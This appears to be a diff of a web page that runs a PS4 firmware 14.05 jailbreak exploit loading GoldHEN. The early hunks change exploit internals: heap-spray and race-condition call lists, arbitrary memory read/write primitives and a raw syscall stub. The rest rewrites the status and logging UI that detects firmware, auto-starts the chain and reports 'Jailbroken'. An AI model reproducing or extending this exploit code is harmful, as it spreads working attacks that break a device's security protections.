-                    for(var dm=1; dm<18 && dm<sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm % scN]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw % scN]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
@@ -1334,6 +1279,8 @@ function run(){
                     var acCanRetry=false, acAtt=0;
                     try{ acAtt=parseInt(sessionStorage.getItem("x1408s_try")||"0",10)||0; acCanRetry=true; }catch(e){}
                     var qBig=function(x){ return (typeof x==="bigint")?x:BigInt(x||0); };
+                    plog("X1408S-RACE","rvHold=0x"+qBig(rf.rvHold).toString(16)+" rvHold2=0x"+qBig(rf.rvHold2).toString(16)+" rvDel=0x"+qBig(rf.rvDel).toString(16)+" rvDel2=0x"+qBig(rf.rvDel2).toString(16)+" rvCre=0x"+qBig(rf.rvCre).toString(16)+" rvCre2=0x"+qBig(rf.rvCre2).toString(16)+" a8=0x"+qBig(rf.a8).toString(16)+" a10=0x"+qBig(rf.a10).toString(16));
+                    plog("X1408S-RACE-T","dtC="+rf.dtC+" holdMs="+rf.holdMs+" w2Ms="+rf.w2Ms+" evH="+rf.evH+" w2to="+(rf.w2to?1:0)+" hto="+(rf.hto?1:0));
                     var qDoSysCode=function(code,num,a0,a1,a2,a3,a4){
                       var off=SYSOFF[num]; if(off===undefined) return "NOOFF";
                       var stub=mp+BigInt(off);
@@ -1387,6 +1334,7 @@ function run(){
                     RW.write64(qOutL,4n); RW.write64(qOutV,0n);
                     qDoSys(118,3n,0xffffn,0x1008n,qOutV,qOutL);
                     var qgs=RW.read64(SCR), qgv=RW.read32(qOutV)>>>0, qgl=RW.read32(qOutL)>>>0;
+                    plog("X1408S-QCHK","mode="+qMode+" gs=0x"+qgs.toString(16)+" gv=0x"+qgv.toString(16)+" gl="+qgl);
                     ;
                     if(qgs===0n && (qgv&0xffff)===0x5678){
                       ;
@@ -1941,7 +1889,6 @@ function run(){
                                   var __rvDup=RW.read64(SCR);
                                   ;
                                   try{ window.__hold=[keep,pool,dv,srcView]; }catch(e){}
-                                  try{ plog("X1408S-DONE","ok"); }catch(e){}
                                   var __hb=0;
                                   setInterval(function(){ __hb++; try{ ; }catch(e){} }, 1000);
                                   ;
@@ -1988,337 +1935,119 @@ function run(){
 var __started=false;
 function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
 document.getElementById("b").onclick=__go;
-
 </script>
 <script>
 (function () {
   if (window.applicationCache && window.applicationCache.status === window.applicationCache.UNCACHED) return;
-  var HISTORY_KEY = 'ps4jb-run-history';
-  var START_KEY = 'fb_1405_start';
-  var logEl = document.getElementById('log');
-  var btn = document.getElementById('b');
-  var splash = document.getElementById('splash');
-  var loader = document.getElementById('loader');
-  var statusEl = document.getElementById('status');
-  var elapsedEl = document.getElementById('elapsedMsg');
-  var doneLabelEl = document.getElementById('doneLabel');
-  var dbgStageEl = document.getElementById('dbgStage');
-  var stuckTimer = 0;
+
+  var logEl = document.getElementById("log");
+  var stEl = document.getElementById("hdr-st");
+  var uaEl = document.getElementById("UA");
   var lines = [];
   var LOGMAX = 400;
   var origPlog = window.plog;
   var origGo = window.__go;
-  var elapsedStart = 0;
-  var elapsedFinalMs = 0;
   var finished = false;
-  var sentDone = false;
-  function formatElapsed(ms) {
-    return Math.floor(Math.max(0, +ms) / 1000) + 's';
-  }
-  function formatLocalDateTime(ms) {
-    var d = new Date(typeof ms === 'number' ? ms : Date.now());
-    function p(n) { return (n < 10 ? '0' : '') + n; }
-    return p(d.getMonth() + 1) + '-' + p(d.getDate()) + ' ' + p(d.getHours()) + ':' + p(d.getMinutes());
-  }
-  function loadHistory() {
-    try {
-      var arr = JSON.parse(localStorage.getItem(HISTORY_KEY) || '[]');
-      return Array.isArray(arr) ? arr : [];
-    } catch (e) { return []; }
-  }
-  function renderHistory() {
-    var list = document.getElementById('historyList');
-    var empty = document.getElementById('historyEmpty');
-    if (!list) return;
-    var arr = loadHistory();
-    list.innerHTML = '';
-    if (!arr.length) {
-      if (empty) empty.hidden = false;
-      return;
-    }
-    if (empty) empty.hidden = true;
-    for (var i = 0; i < Math.min(arr.length, 6); i++) {
-      var e = arr[i];
-      var row = document.createElement('div');
-      row.className = 'hrow';
-      var left = document.createElement('span');
-      left.className = 'hmeta';
-      if (e.ts) {
-        var ds = document.createElement('span');
-        ds.className = 'hdate';
-        ds.textContent = formatLocalDateTime(e.ts);
-        left.appendChild(ds);
-      }
-      var right = document.createElement('span');
-      right.className = (e.result === 'ok' ? 'ok' : 'fail') + ' hdur';
-      var dur = e.duration || (e.ms != null ? formatElapsed(e.ms) : '');
-      right.textContent = (e.result === 'ok' ? 'OK' : 'FAIL') + (dur ? ('  ' + dur) : '');
-      row.appendChild(left);
-      row.appendChild(right);
-      list.appendChild(row);
-    }
-  }
-  function recordRun(result) {
-    var ms = elapsedFinalMs || (elapsedStart ? (Date.now() - elapsedStart) : 0);
-    var arr = loadHistory();
-    arr.unshift({
-      ts: Date.now(),
-      chain: 'FontFace',
-      fw: '14.05',
-      result: result,
-      ms: ms,
-      duration: formatElapsed(ms)
-    });
-    if (arr.length > 12) arr = arr.slice(0, 12);
-    try { localStorage.setItem(HISTORY_KEY, JSON.stringify(arr)); } catch (e) {}
-    renderHistory();
-  }
-  (function bindHistoryClear() {
-    var clr = document.getElementById('historyClear');
-    if (!clr) return;
-    function go() {
-      if (!window.confirm || window.confirm('Clear run history?')) {
-        try { localStorage.setItem(HISTORY_KEY, '[]'); } catch (e) {}
-        renderHistory();
-      }
-    }
-    clr.onclick = go;
-    clr.onkeydown = function (e) {
-      var k = e.keyCode || e.which;
-      if (k === 13 || k === 32) { go(); if (e.preventDefault) e.preventDefault(); }
-    };
-  })();
 
-  function setRunStep(step) {
-    var box = document.getElementById('runSteps');
-    if (!box) return;
-    var items = box.querySelectorAll('.rstep');
-    for (var i = 0; i < items.length; i++) {
-      var n = parseInt(items[i].getAttribute('data-step'), 10);
-      var cls = 'rstep';
-      if (step >= 3 || n < step) cls += ' done';
-      else if (n === step) cls += ' active';
-      items[i].className = cls;
-    }
+  function setSt(text, cls) {
+    if (!stEl) return;
+    stEl.textContent = text;
+    stEl.className = cls || "";
   }
-  function showRunning() {
-    if (!elapsedStart) {
-      try {
-        var saved = parseInt(sessionStorage.getItem(START_KEY) || '0', 10);
-        elapsedStart = saved > 0 ? saved : Date.now();
-        sessionStorage.setItem(START_KEY, String(elapsedStart));
-      } catch (e) {
-        elapsedStart = Date.now();
-      }
-    }
-    if (splash) splash.hidden = true;
-    if (loader) loader.hidden = false;
-    document.body.className = 'running';
-    if (statusEl) statusEl.textContent = 'Preparing...';
-    window.__stRender = function (cur) {
-        if (!dbgStageEl) return;
-        var rows = dbgStageEl.querySelectorAll('.st-row');
-        for (var i = 0; i < rows.length; i++) {
-          var r = rows[i];
-          var ic = r.querySelector('.st-ic');
-          if (i < cur) {
-            r.className = 'st-row done';
-            if (ic) ic.innerHTML = '&#10003;';
-          } else if (i === cur) {
-            r.className = 'st-row active';
-            if (ic) ic.innerHTML = '&#9679;';
-          } else {
-            r.className = 'st-row';
-            if (ic) ic.innerHTML = '&#9675;';
-          }
-        }
-      };
-      if (dbgStageEl) {
-        window.__stIdx = 0;
-        window.__stRender(0);
-      }
-    setRunStep(1);
-    if (stuckTimer) clearTimeout(stuckTimer);
-    stuckTimer = setTimeout(function () {
-      if (finished) return;
-      if (statusEl) statusEl.textContent = 'Stuck (120s+) - Refresh or Restart PS4';
-      sendTail('TIMEOUT-120S');
-    }, 120000);
+  function classFor(text) {
+    if (/FAIL|ERROR|THREW|MISMATCH|WRONG|MISSING|TIMEOUT|ABORT|NOMATCH|MISS\b|SKIP|NOWIN/i.test(text)) return "bad";
+    if (/RETRY|WARN|NO WIN/i.test(text)) return "warn";
+    if (/DONE|OK|PROVEN|READY|PASS|HIT|WIN|FOUND/i.test(text)) return "ok";
+    return "";
   }
-  function finishOk() {
-    if (finished) return;
-    finished = true;
-    if (stuckTimer) { clearTimeout(stuckTimer); stuckTimer = 0; }
-    elapsedFinalMs = elapsedStart ? (Date.now() - elapsedStart) : 0;
-    try { sessionStorage.removeItem(START_KEY); } catch (e) {}
-    try { sessionStorage.setItem('fb_jb_done', '1'); } catch (e) {}
-    if (elapsedEl) elapsedEl.textContent = formatElapsed(elapsedFinalMs);
-    if (statusEl) { statusEl.textContent = 'Jailbroken ✔'; statusEl.className = 'ok'; }
-    setRunStep(3);
-    if (window.__stRender) { window.__stIdx = 6; window.__stRender(6); }
-    document.body.className = 'done';
-    recordRun('ok');
-  }
-  function finishFail() {
-    if (finished) return;
-    finished = true;
-    elapsedFinalMs = elapsedStart ? (Date.now() - elapsedStart) : 0;
-    try { sessionStorage.removeItem(START_KEY); } catch (e) {}
-    if (elapsedEl) elapsedEl.textContent = formatElapsed(elapsedFinalMs);
-    if (statusEl) { statusEl.textContent = 'Jailbreak failed - refresh and try again'; statusEl.className = 'bad'; }
-    document.body.className = 'fail';
-    recordRun('fail');
-  }
-
-  function addLine(text) {
-    var dt = elapsedStart ? ((Date.now() - elapsedStart) / 1000).toFixed(1) : '0.0';
-    var line = '+' + dt + 's  ' + text;
-    lines.push(line);
+  function addLine(text, forceCls) {
+    lines.push(text);
     if (lines.length > LOGMAX) lines.shift();
     if (!logEl) return;
-    var row = document.createElement('div');
-    row.textContent = line;
+    var row = document.createElement("div");
+    row.textContent = text;
+    var cls = forceCls || classFor(text);
+    if (cls) row.className = cls;
     logEl.appendChild(row);
     while (logEl.childNodes.length > LOGMAX) logEl.removeChild(logEl.firstChild);
     logEl.scrollTop = logEl.scrollHeight;
   }
-  function sendTail() {}
-
-  window.__go = function () {
-    showRunning();
-    if (typeof origGo === 'function') origGo();
-  };
-  if (btn) btn.onclick = window.__go;
+  function finishOk() {
+    if (finished) return;
+    finished = true;
+    try { sessionStorage.setItem("fj_jb_done", "1"); } catch (e) {}
+    setSt("Jailbroken ✔", "ok");
+    document.body.className = "done";
+    addLine("KEX  GoldHEN launched", "ok");
+  }
+  function finishFail(label) {
+    if (finished) return;
+    finished = true;
+    setSt(label || "Jailbreak failed - refresh and try again", "bad");
+    document.body.className = "fail";
+  }
 
   window.plog = function (tag, detail) {
     try { if (origPlog) origPlog(tag, detail); } catch (e) {}
-    var t = String(tag || '');
-    var text = t + (detail === undefined || detail === null || detail === '' ? '' : '  ' + String(detail));
+    var t = String(tag || "");
+    var text = t + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
     addLine(text);
-    if (t === 'X1408S-DONE') {
+
+    if (t === "X1408S-DONE") {
       finishOk();
-      if (!sentDone) { sentDone = true; sendTail('DONE'); }
       return;
     }
-    if (t === 'X1408S-RETRY') {
-      if (statusEl) statusEl.textContent = 'Please wait...';
-      sendTail('RETRY');
+    if (/ERR|FAIL|ABORT|MISS|NOMATCH|THREW|MISMATCH/i.test(text)) {
+      finishFail(/RETRY|NOWIN/.test(t) ? "Retrying..." : "Jailbreak failed - refresh and try again");
       return;
-    }
-    if (dbgStageEl && t && window.__stRender) {
-      var nextIdx = -1;
-      if (/^X1408S-(IFRAME|FONT|FACE2|S1|HIT|WARM|FREED)/.test(t)) nextIdx = 0;
-      else if (/^X1408S-(STR|ACC|VT|VTAB|SLOTS|CANDS|FOUND|BASE64|VER|PRE|CF|PTR|JS|WIN|CHAIN|BUF|OFF|PATCH1|API|TEST)/.test(t)) nextIdx = 1;
-      else if (/^X1408S-(START|GOLDFETCH|DCE|WORKER|WENTER|G-T)/.test(t)) nextIdx = 2;
-      else if (/^X1408S-(SCANSOCK|MCP|MC-ENUM|MCENUM|MC-FOUND|SCAN|RIG|W1-READY|W2TRY|W2-READY)/.test(t)) nextIdx = 3;
-      else if (/^X1408S-(PSPAWN|PMISS|PWIREERR|PARKS|CMD|MAP|PAYMAP|SPRAY|SETRL|GETRL|PERS|HIMAP|LOGSOCK|SETUP|SUB0R|STOP|PREFILL)/.test(t)) nextIdx = 4;
-      else if (t === 'X1408S-DONE') nextIdx = 6;
-      if (nextIdx >= 0) {
-        var prevIdx = typeof window.__stIdx === 'number' ? window.__stIdx : 0;
-        if (nextIdx > prevIdx) {
-          window.__stIdx = nextIdx;
-          window.__stRender(window.__stIdx);
-        }
-      }
     }
     if (/^X1408S-(START|WORKER|MC|SCAN|RIG|G-T|WENTER|DCE|GOLDFETCH|PIVOT|MAIN|PSPAWN|PARKS)/.test(t)) {
-      if (statusEl) statusEl.textContent = 'Please wait...';
-      setRunStep(2);
-    }
-
-    if (/^(X1408S-FAIL|X1408S-ABORT|X1408S-WORKER-INIT-FAIL)$/.test(t)) {
-      finishFail();
+      setSt("Jailbreaking... Please wait", "run");
     }
   };
 
   try {
-    window.__kexAttempt = (parseInt(sessionStorage.getItem('x1408s_try') || '0', 10) || 0) + 1;
+    window.__kexAttempt = (parseInt(sessionStorage.getItem("x1408s_try") || "0", 10) || 0) + 1;
   } catch (e) { window.__kexAttempt = 1; }
 
-  var uaStr = navigator.userAgent || '';
+  var uaStr = navigator.userAgent || "";
+  if (uaEl) uaEl.textContent = "Running on: " + uaStr;
+
   var fwMatch = /PlayStation\s+4[\/ ](\d+)\.(\d+)/i.exec(uaStr);
   var fwKey = null, fwnum = null;
   if (fwMatch) {
     var ms = parseInt(fwMatch[2], 16).toString(16);
-    if (ms.length < 2) ms = '0' + ms;
-    fwKey = fwMatch[1] + '.' + ms;
+    if (ms.length < 2) ms = "0" + ms;
+    fwKey = fwMatch[1] + "." + ms;
     fwnum = parseInt(fwMatch[1], 10) * 100 + parseInt(ms, 10);
   }
-  var forced = location.search.indexOf('force=1') >= 0;
+  var forced = location.search.indexOf("force=1") >= 0;
   var supported = forced || (fwnum === 1405);
 
-  var ph = document.getElementById('payloadHint');
-  if (ph) ph.textContent = 'GoldHEN v2.4b19.3 for FW 14.05';
-  var uaEl = document.getElementById('UA');
-  if (uaEl) uaEl.textContent = 'Running on: ' + uaStr;
-  renderHistory();
+  var already = false;
+  try { already = sessionStorage.getItem("fj_jb_done") === "1"; } catch (e) {}
 
-  window.addEventListener('error', function (e) {
-    addLine('JS-ERR  ' + (e && e.message ? e.message : 'error'));
-    sendTail('JS-ERR');
-  });
-  window.addEventListener('pagehide', function () {
-    sendTail('PAGEHIDE');
+  addLine("FATJASUN  //  PS4 14.05  //  GoldHEN v2.4b19.3", "dim");
+  addLine("KEX  app " + (fwKey ? ("PS4 " + fwKey) : uaStr || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
+
+  window.addEventListener("error", function (e) {
+    addLine("JS-ERR  " + (e && e.message ? e.message : "error"), "bad");
   });
 
-  try {
-    if (location.hash === '#auto' && window.history && history.replaceState) {
-      history.replaceState(null, '', location.pathname);
-    }
-    var already = sessionStorage.getItem('fb_jb_done') === '1';
-    try { sessionStorage.removeItem('fb_1405_run_once'); } catch (eR) {}
-    if (!supported) {
-      if (statusEl) {
-        statusEl.textContent = 'UNSUPPORTED FIRMWARE (PS4 14.05 only)';
-        statusEl.className = 'bad';
-      }
-      addLine('UNSUPPORTED FIRMWARE: ' + (fwKey ? ('PS4 ' + fwKey) : 'Non-PS4 browser') + ' (requires PS4 14.05)');
-    } else if (already) {
-      if (statusEl) { statusEl.textContent = 'Already jailbroken this session.'; statusEl.className = 'ok'; }
-      setRunStep(3);
-    } else {
-      showRunning();
-      if (statusEl) statusEl.textContent = 'Starting in 1s...';
-      setTimeout(function () { window.__go(); }, 1000);
-    }
-  } catch (e) {}
-})();
-</script>
-
-<script>
-/* Offline cache status (legacy AppCache; available only in supporting browsers). */
-(function () {
-  if (!("applicationCache" in window)) return;
-  var appCache = window.applicationCache;
-  var log = document.getElementById("log");
-  function note(message) {
-    if (!log) return;
-    var row = document.createElement("div");
-    row.textContent = "OFFLINE CACHE  " + message;
-    row.style.cssText = "color:#b9a0d8;font-size:11px;line-height:1.4;word-break:break-word";
-    log.appendChild(row);
-    log.scrollTop = log.scrollHeight;
+  if (!supported) {
+    setSt("UNSUPPORTED FIRMWARE (PS4 14.05 only)", "bad");
+    addLine("UNSUPPORTED FIRMWARE: " + (fwKey ? ("PS4 " + fwKey) : "Non-PS4 browser") + " (requires PS4 14.05)", "bad");
+  } else if (already) {
+    setSt("Already jailbroken this session.", "ok");
+    addLine("Already jailbroken this session.", "ok");
+  } else {
+    setSt("Starting in 1s...", "run");
+    setTimeout(function () {
+      setSt("Preparing...", "run");
+      if (typeof origGo === "function") origGo();
+    }, 1000);
   }
-  appCache.addEventListener("cached", function () {
-    note("READY — this page is available offline.");
-  }, false);
-  appCache.addEventListener("updateready", function () {
-    try { appCache.swapCache(); } catch (e) {}
-    note("UPDATED — cached version is ready.");
-  }, false);
-  appCache.addEventListener("obsolete", function () {
-    note("Manifest is obsolete; reload while online.");
-  }, false);
-  appCache.addEventListener("error", function () {
-    note("CACHE ERROR — check that cache.manifest is served as text/cache-manifest.");
-  }, false);
-  appCache.addEventListener("noupdate", function () {
-    note("UP TO DATE.");
-  }, false);
-  if (appCache.status === appCache.CACHED) note("READY — offline cache is available.");
-  else if (appCache.status === appCache.UNCACHED) note("Waiting for the first online cache download.");
 })();
 </script>
-
 </body>
 </html>
